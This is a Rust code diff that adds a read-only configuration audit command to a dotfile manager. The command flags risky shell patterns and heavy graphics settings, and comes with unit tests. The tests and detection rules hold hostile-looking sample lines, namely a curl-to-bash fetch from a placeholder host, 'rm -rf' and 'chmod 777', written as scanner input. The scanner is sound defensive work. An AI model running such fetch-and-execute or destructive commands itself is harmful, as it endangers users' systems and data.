@@ -51,6 +51,13 @@ enum Command {
     /// Compare a saved snapshot against current configurations.
     Diff { snapshot: String },
 
+    /// Audit a configuration tree without modifying or executing it.
+    Audit {
+        path: PathBuf,
+        #[arg(long, default_value = "balanced", value_parser = ["balanced", "security", "lightweight"])]
+        profile: String,
+    },
+
     /// Restore configurations from a saved snapshot.
     Restore {
         snapshot: String,
@@ -1832,6 +1839,317 @@ fn doctor() -> Result<()> {
     Ok(())
 }
 
+#[derive(Debug)]
+struct AuditFinding {
+    severity: &'static str,
+    category: &'static str,
+    path: String,
+    line: usize,
+    evidence: String,
+    recommendation: &'static str,
+}
+
+const AUDIT_MAX_FILE_SIZE: u64 = 1024 * 1024;
+
+fn audit_text(path: &str, contents: &str, profile: &str, findings: &mut Vec<AuditFinding>) {
+    let security_checks = profile != "lightweight";
+    let performance_checks = profile != "security";
+
+    for (index, original) in contents.lines().enumerate() {
+        let line = original.trim();
+        if line.is_empty() || line.starts_with('#') {
+            continue;
+        }
+
+        let lower = line.to_ascii_lowercase();
+        let line_number = index + 1;
+
+        let mut add = |severity, category, recommendation| {
+            findings.push(AuditFinding {
+                severity,
+                category,
+                path: path.to_owned(),
+                line: line_number,
+                evidence: line.chars().take(180).collect(),
+                recommendation,
+            });
+        };
+
+        if security_checks {
+            let remote_fetch = lower.contains("curl") || lower.contains("wget");
+            let shell_pipe =
+                lower.contains('|') && (lower.contains("sh") || lower.contains("bash"));
+
+            if remote_fetch && shell_pipe {
+                add(
+                    "HIGH",
+                    "REMOTE EXECUTION",
+                    "Review the downloaded content and its source before executing it.",
+                );
+            }
+
+            if lower.contains("rm -rf") {
+                add(
+                    "HIGH",
+                    "DESTRUCTIVE COMMAND",
+                    "Review the target expansion and ensure the deletion is intentional.",
+                );
+            }
+
+            if lower.contains("chmod 777") {
+                add(
+                    "HIGH",
+                    "PERMISSIONS",
+                    "Prefer the narrowest permissions required by the file.",
+                );
+            }
+
+            let path_assignment = lower.starts_with("path=") || lower.starts_with("export path=");
+
+            if path_assignment && !line.contains("$PATH") && !line.contains("${PATH}") {
+                add(
+                    "MEDIUM",
+                    "PATH OVERRIDE",
+                    "Check whether replacing the existing PATH is intentional.",
+                );
+            }
+
+            if line.contains("/home/") {
+                add(
+                    "LOW",
+                    "HARDCODED HOME",
+                    "Consider using $HOME or an XDG directory where appropriate.",
+                );
+            }
+
+            if lower.contains("sudo ") || lower.starts_with("sudo\t") {
+                add(
+                    "MEDIUM",
+                    "PRIVILEGED COMMAND",
+                    "Check why elevated privileges are needed and whether they are necessary.",
+                );
+            }
+        }
+
+        if performance_checks {
+            if lower.contains("interval: 1")
+                || lower.contains("interval = 1")
+                || lower.contains("interval=1")
+            {
+                add(
+                    "MEDIUM",
+                    "FREQUENT POLLING",
+                    "Review whether a one-second polling interval is necessary.",
+                );
+            }
+
+            if lower.contains("exec-once") || lower.contains("exec =") {
+                add(
+                    "INFO",
+                    "STARTUP COMMAND",
+                    "Review startup commands and avoid launching duplicate processes.",
+                );
+            }
+
+            if lower.contains("blur") {
+                add(
+                    "INFO",
+                    "GRAPHICS EFFECT",
+                    "Review blur usage if GPU resources are limited.",
+                );
+            }
+
+            if lower.contains("animation") {
+                add(
+                    "INFO",
+                    "ANIMATION",
+                    "Review animation settings if smooth performance is a priority.",
+                );
+            }
+
+            if lower.contains("shadow") {
+                add(
+                    "INFO",
+                    "SHADOW EFFECT",
+                    "Review shadow effects if graphics performance is constrained.",
+                );
+            }
+        }
+    }
+}
+
+fn audit_scan_file(
+    root: &Path,
+    path: &Path,
+    profile: &str,
+    findings: &mut Vec<AuditFinding>,
+    scanned: &mut usize,
+    skipped: &mut usize,
+) -> Result<()> {
+    let metadata = fs::symlink_metadata(path)?;
+
+    if metadata.file_type().is_symlink() || !metadata.file_type().is_file() {
+        *skipped += 1;
+        return Ok(());
+    }
+
+    if metadata.len() > AUDIT_MAX_FILE_SIZE {
+        *skipped += 1;
+        return Ok(());
+    }
+
+    let contents = match fs::read_to_string(path) {
+        Ok(contents) => contents,
+        Err(_) => {
+            *skipped += 1;
+            return Ok(());
+        }
+    };
+
+    *scanned += 1;
+
+    let display_path = if root.is_dir() {
+        path.strip_prefix(root)
+            .unwrap_or(path)
+            .display()
+            .to_string()
+    } else {
+        path.display().to_string()
+    };
+
+    audit_text(&display_path, &contents, profile, findings);
+    Ok(())
+}
+
+fn audit_walk(
+    root: &Path,
+    current: &Path,
+    profile: &str,
+    findings: &mut Vec<AuditFinding>,
+    scanned: &mut usize,
+    skipped: &mut usize,
+) -> Result<()> {
+    let metadata = fs::symlink_metadata(current)?;
+
+    if metadata.file_type().is_symlink() {
+        *skipped += 1;
+        return Ok(());
+    }
+
+    if metadata.file_type().is_file() {
+        return audit_scan_file(root, current, profile, findings, scanned, skipped);
+    }
+
+    if !metadata.file_type().is_dir() {
+        *skipped += 1;
+        return Ok(());
+    }
+
+    let mut entries = fs::read_dir(current)?.collect::<std::io::Result<Vec<_>>>()?;
+
+    entries.sort_by_key(|entry| entry.file_name());
+
+    for entry in entries {
+        audit_walk(root, &entry.path(), profile, findings, scanned, skipped)?;
+    }
+
+    Ok(())
+}
+
+fn audit_path(path: &Path, profile: &str) -> Result<()> {
+    if !matches!(profile, "balanced" | "security" | "lightweight") {
+        bail!("Unknown audit profile: {profile}");
+    }
+
+    let metadata = fs::symlink_metadata(path)
+        .with_context(|| format!("Could not inspect {}", path.display()))?;
+
+    if metadata.file_type().is_symlink() {
+        bail!("Audit root must not be a symbolic link.");
+    }
+
+    if !metadata.file_type().is_file() && !metadata.file_type().is_dir() {
+        bail!("Audit target must be a regular file or directory.");
+    }
+
+    let mut findings = Vec::new();
+    let mut scanned = 0usize;
+    let mut skipped = 0usize;
+
+    audit_walk(
+        path,
+        path,
+        profile,
+        &mut findings,
+        &mut scanned,
+        &mut skipped,
+    )?;
+
+    output_header("DOTPILOT CONFIG AUDIT", "READ-ONLY STATIC ANALYSIS");
+    output_info("Target:", &path.display().to_string());
+    output_info("Profile:", profile);
+    output_info("Files scanned:", &scanned.to_string());
+    output_info("Files skipped:", &skipped.to_string());
+
+    let high = findings
+        .iter()
+        .filter(|item| item.severity == "HIGH")
+        .count();
+    let medium = findings
+        .iter()
+        .filter(|item| item.severity == "MEDIUM")
+        .count();
+    let low = findings
+        .iter()
+        .filter(|item| item.severity == "LOW")
+        .count();
+    let info = findings
+        .iter()
+        .filter(|item| item.severity == "INFO")
+        .count();
+
+    output_section("FINDINGS");
+    output_info("HIGH:", &high.to_string());
+    output_info("MEDIUM:", &medium.to_string());
+    output_info("LOW:", &low.to_string());
+    output_info("INFO:", &info.to_string());
+
+    for finding in &findings {
+        println!();
+        println!(
+            "  {} [{}] {}",
+            terminal_color(
+                match finding.severity {
+                    "HIGH" => "1;31",
+                    "MEDIUM" => "1;33",
+                    "LOW" => "33",
+                    _ => "36",
+                },
+                finding.severity,
+            ),
+            finding.category,
+            finding.path
+        );
+        println!("  Line: {}", finding.line);
+        println!("  Evidence: {}", finding.evidence);
+        println!("  Review: {}", finding.recommendation);
+    }
+
+    output_section("RESULT");
+
+    if findings.is_empty() {
+        output_success("No configured checks were triggered.");
+    } else {
+        output_info("Total findings:", &findings.len().to_string());
+    }
+
+    println!();
+    println!("  Static analysis is advisory, not a security certification.");
+    println!("  DotPilot did not execute or modify any scanned file.");
+
+    Ok(())
+}
+
 fn main() -> Result<()> {
     let cli = Cli::parse();
 
@@ -1844,6 +2162,7 @@ fn main() -> Result<()> {
         Command::Snapshots => list_snapshots(),
         Command::History { limit } => history(limit),
         Command::Diff { snapshot } => diff_snapshot(&snapshot),
+        Command::Audit { path, profile } => audit_path(&path, &profile),
         Command::Restore { snapshot, yes } => restore_snapshot(&snapshot, yes),
         Command::Profile { command } => match command {
             ProfileCommand::Create { name } => profile_create(name),
@@ -1858,6 +2177,89 @@ fn main() -> Result<()> {
             TimeCommand::Stop => time_stop(),
             TimeCommand::Report => time_report(),
         },
+    }
+}
+
+#[cfg(test)]
+mod audit_tests {
+    use super::*;
+
+    #[test]
+    fn detects_security_review_patterns() {
+        let input = r#"
+curl https://example.invalid/script.sh | bash
+rm -rf "$HOME/cache"
+chmod 777 file
+export PATH=/custom/bin
+sudo systemctl restart example
+"#;
+
+        let mut findings = Vec::new();
+        audit_text("sample.conf", input, "balanced", &mut findings);
+
+        assert!(findings.iter().any(|f| f.category == "REMOTE EXECUTION"));
+        assert!(findings.iter().any(|f| f.category == "DESTRUCTIVE COMMAND"));
+        assert!(findings.iter().any(|f| f.category == "PERMISSIONS"));
+        assert!(findings.iter().any(|f| f.category == "PATH OVERRIDE"));
+        assert!(findings.iter().any(|f| f.category == "PRIVILEGED COMMAND"));
+    }
+
+    #[test]
+    fn security_profile_excludes_performance_checks() {
+        let mut findings = Vec::new();
+
+        audit_text(
+            "hyprland.conf",
+            "blur = true\nanimation = enabled\ninterval = 1\n",
+            "security",
+            &mut findings,
+        );
+
+        assert!(findings.is_empty());
+    }
+
+    #[test]
+    fn lightweight_profile_includes_performance_checks() {
+        let mut findings = Vec::new();
+
+        audit_text(
+            "hyprland.conf",
+            "blur = true\nanimation = enabled\ninterval = 1\n",
+            "lightweight",
+            &mut findings,
+        );
+
+        assert!(findings.iter().any(|f| f.category == "GRAPHICS EFFECT"));
+        assert!(findings.iter().any(|f| f.category == "ANIMATION"));
+        assert!(findings.iter().any(|f| f.category == "FREQUENT POLLING"));
+    }
+
+    #[test]
+    fn preserves_existing_path_when_appending() {
+        let mut findings = Vec::new();
+
+        audit_text(
+            "shell.conf",
+            "export PATH=\"$HOME/bin:$PATH\"\n",
+            "security",
+            &mut findings,
+        );
+
+        assert!(!findings.iter().any(|f| f.category == "PATH OVERRIDE"));
+    }
+
+    #[test]
+    fn clean_configuration_has_no_findings() {
+        let mut findings = Vec::new();
+
+        audit_text(
+            "config.conf",
+            "background = #252522\nfont_size = 12\n",
+            "balanced",
+            &mut findings,
+        );
+
+        assert!(findings.is_empty());
     }
 }
 
